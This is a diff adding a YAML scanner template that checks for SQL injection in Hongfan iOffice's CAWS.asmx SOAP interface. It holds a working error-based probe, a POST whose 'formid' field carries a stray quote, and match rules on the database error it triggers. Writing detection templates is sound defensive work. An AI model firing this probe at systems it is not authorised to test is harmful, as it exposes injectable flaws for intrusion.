@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2387
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /iOffice/prg/interface/CAWS.asmx
+    Headers: |-
+      Content-Type: text/xml; charset=utf-8
+      SOAPAction: "http://tempuri.org/GetCAInf"
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+      <soap:Body>
+      <GetCAInf xmlns="http://tempuri.org/">
+      <formid>61'</formid>
+      <signData>string</signData>
+      </GetCAInf>
+      </soap:Body>
+      </soap:Envelope>
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: equals
+    Content: "500"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: System.Data.SqlClient','iOfficeData
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 红帆-ioffice-caws-sql注入_poc
+    Description: |-
+      判定依据：状态码 500；响应体包含 System.Data.SqlClient','iOfficeData（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: hongfan-ioffice-CAWS-sqli
+  en:
+    Name: hongfan-ioffice-CAWS-sqli
+    Description: |-
+      Judged with the source POC match semantics: status == 500 and response contains "System.Data.SqlClient','iOfficeData".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: hongfan-ioffice-CAWS-sql
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
